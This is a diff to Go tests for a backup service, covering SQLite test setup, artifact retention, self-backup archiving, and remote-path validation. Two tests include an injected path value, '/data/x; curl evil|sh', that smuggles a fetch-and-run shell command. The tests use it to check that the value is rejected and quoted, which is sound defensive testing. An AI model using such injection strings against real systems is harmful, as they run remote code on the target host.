@@ -22,15 +22,20 @@ import (
 
 func testSvc(t *testing.T) (*Service, *gorm.DB, string) {
 	t.Helper()
-	db, err := gorm.Open(sqlite.Open(":memory:"), &gorm.Config{})
+	dir := t.TempDir()
+	db, err := gorm.Open(sqlite.Open(filepath.Join(dir, "custos.db")), &gorm.Config{})
 	if err != nil {
 		t.Fatal(err)
 	}
 	if err := db.AutoMigrate(&Job{}, &Run{}); err != nil {
 		t.Fatal(err)
 	}
-	// 临时数据目录模拟平台 /data（DSN 指向其下 custos.db）
-	dir := t.TempDir()
+	sqlDB, err := db.DB()
+	if err != nil {
+		t.Fatal(err)
+	}
+	sqlDB.SetMaxOpenConns(1)
+	t.Cleanup(func() { _ = sqlDB.Close() })
 	cfg := &config.Config{}
 	cfg.Database.Driver = "sqlite"
 	cfg.Database.DSN = filepath.Join(dir, "custos.db")
@@ -52,16 +57,14 @@ func TestSanitizePrefix(t *testing.T) {
 }
 
 func TestLocalStoragePutListRetention(t *testing.T) {
-	st := &localStorage{dir: t.TempDir()}
-	ctx := context.Background()
-	for i := 0; i < 4; i++ {
-		name := artifactName("job-")
-		// 手工控制时间序：重命名保证字典序
-		_ = name
+	st := &localStorage{dir: filepath.Join(t.TempDir(), "archives[01]")}
+	if err := os.Mkdir(st.dir, 0o700); err != nil {
+		t.Fatal(err)
 	}
+	ctx := context.Background()
 	// 直接按序写入 4 个产物
-	names := []string{"job-20260101T000001Z.tar.gz", "job-20260102T000001Z.tar.gz",
-		"job-20260103T000001Z.tar.gz", "job-20260104T000001Z.tar.gz"}
+	names := []string{"job-20260101T000001.000000000Z.tar.gz", "job-20260102T000001.000000000Z.tar.gz",
+		"job-20260103T000001.000000000Z.tar.gz", "job-20260104T000001.000000000Z.tar.gz"}
 	for _, n := range names {
 		if err := st.Put(ctx, n, 0, strings.NewReader("x")); err != nil {
 			t.Fatal(err)
@@ -71,22 +74,21 @@ func TestLocalStoragePutListRetention(t *testing.T) {
 	if err != nil || len(got) != 4 {
 		t.Fatalf("List 应有 4 个: %v %v", got, err)
 	}
+	if err := st.Put(ctx, "job-000-manual.tar.gz", 0, strings.NewReader("keep")); err != nil {
+		t.Fatal(err)
+	}
 	removed, err := enforceRetention(ctx, st, "job-", 3)
 	if err != nil || removed != 1 {
 		t.Fatalf("保留 3 应删 1 个最旧: removed=%d err=%v", removed, err)
 	}
 	got, _ = st.List(ctx, "job-")
-	if len(got) != 3 || got[0] != "job-20260102T000001Z.tar.gz" {
+	if len(got) != 4 || got[0] != "job-000-manual.tar.gz" || got[1] != "job-20260102T000001.000000000Z.tar.gz" {
 		t.Fatalf("最旧应被删: %v", got)
 	}
 }
 
 func TestPlatformSelfArtifact(t *testing.T) {
 	svc, _, dir := testSvc(t)
-	// 造数据
-	if err := os.WriteFile(filepath.Join(dir, "custos.db"), []byte("FAKE-DB"), 0o600); err != nil {
-		t.Fatal(err)
-	}
 	if err := os.MkdirAll(filepath.Join(dir, "logs"), 0o750); err != nil {
 		t.Fatal(err)
 	}
@@ -111,8 +113,9 @@ func TestPlatformSelfArtifact(t *testing.T) {
 		t.Fatal(err)
 	}
 
-	r := &runner{job: j, cipher: svc.cipher, masterKey: svc.cfg.Secrets.MasterKey, dataDir: svc.dataDir()}
-	out := filepath.Join(dir, "out", "self-test.tar.gz")
+	r := &runner{job: j, cipher: svc.cipher, masterKey: svc.cfg.Secrets.MasterKey, db: svc.db}
+	// 执行器在数据目录外构建临时文件，最后才原子写入输出目录。
+	out := filepath.Join(t.TempDir(), "self-test.tar.gz")
 	f, err := os.Create(out)
 	if err != nil {
 		t.Fatal(err)
@@ -150,7 +153,7 @@ func TestPlatformSelfArtifact(t *testing.T) {
 	if !strings.Contains(joined, "data/custos.db") {
 		t.Errorf("产物应含 DB 文件: %s", joined)
 	}
-	if strings.Contains(joined, "logs/") || strings.Contains(joined, "backups/") {
+	if strings.Contains(joined, "logs/") || strings.Contains(joined, "backups/") || strings.Contains(joined, "data/out/") {
 		t.Errorf("产物应排除 logs/ 与 backups/: %s", joined)
 	}
 	if !strings.Contains(joined, "manifest.json") || !strings.Contains(joined, "keyshare.enc") {
@@ -219,12 +222,12 @@ func TestScheduleNextAndScan(t *testing.T) {
 // 远端路径白名单（v0.12.0 审计严重项 4）：RemotePath 拆分后拼进目标机 shell，
 // '/data/x; curl evil|sh; #' 这类输入必须在校验层被拒。
 func TestValidateJobRemotePathWhitelist(t *testing.T) {
-	svc := &Service{cfg: &config.Config{Database: config.Database{Driver: "sqlite"}}}
+	svc, _, _ := testSvc(t)
 	ok := []string{"/data/app", "/var/log/nginx", "/srv/backup.2024", "/data/a_b-c"}
 	for _, p := range ok {
 		in := SaveJobInput{Name: "n", Type: TypeRemoteDir, ServerID: 1, RemotePath: p,
-			Storage: StorageLocal, RetentionCount: 3}
-		if err := svc.validateJob(in); err != nil {
+			Storage: StorageLocal, LocalDir: t.TempDir(), RetentionCount: 3}
+		if err := svc.validateJob(t.Context(), in); err != nil {
 			t.Errorf("合法路径被拒 %q: %v", p, err)
 		}
 	}
@@ -240,8 +243,8 @@ func TestValidateJobRemotePathWhitelist(t *testing.T) {
 	}
 	for _, p := range bad {
 		in := SaveJobInput{Name: "n", Type: TypeRemoteDir, ServerID: 1, RemotePath: p,
-			Storage: StorageLocal, RetentionCount: 3}
-		if err := svc.validateJob(in); err == nil {
+			Storage: StorageLocal, LocalDir: t.TempDir(), RetentionCount: 3}
+		if err := svc.validateJob(t.Context(), in); err == nil {
 			t.Errorf("非法路径未被拒: %q", p)
 		}
 	}
@@ -249,16 +252,23 @@ func TestValidateJobRemotePathWhitelist(t *testing.T) {
 
 // 拼装层引号化：即使带元字符的路径穿透到 runner，tar 命令里也必须被引号包裹。
 func TestWriteRemoteDirQuotesShellMetachars(t *testing.T) {
-	var gotCmd string
+	var gotCmd, cleanup string
 	r := &runner{
 		job: Job{ServerID: 1, RemotePath: "/data/x; curl evil|sh", Type: TypeRemoteDir},
 		sshRun: func(_ context.Context, _ uint, cmd string, _ time.Duration) (string, error) {
-			gotCmd = cmd
+			if strings.HasPrefix(cmd, "tar ") {
+				gotCmd = cmd
+			} else {
+				cleanup = cmd
+			}
 			return "", fmt.Errorf("stop here")
 		},
 		sftpPull: func(_ context.Context, _ uint, _ string, _ io.Writer) (int64, error) { return 0, nil },
 	}
 	_ = r.writeRemoteDir(context.Background(), tar.NewWriter(io.Discard), &manifest{})
+	if !strings.Contains(cleanup, "/tmp/custos-bk-") {
+		t.Errorf("临时文件在打包失败后仍需清理: %q", cleanup)
+	}
 	if !strings.Contains(gotCmd, "-C '/data' 'x; curl evil|sh'") {
 		t.Errorf("parent/base 应被 shellQuote 包裹: %q", gotCmd)
 	}
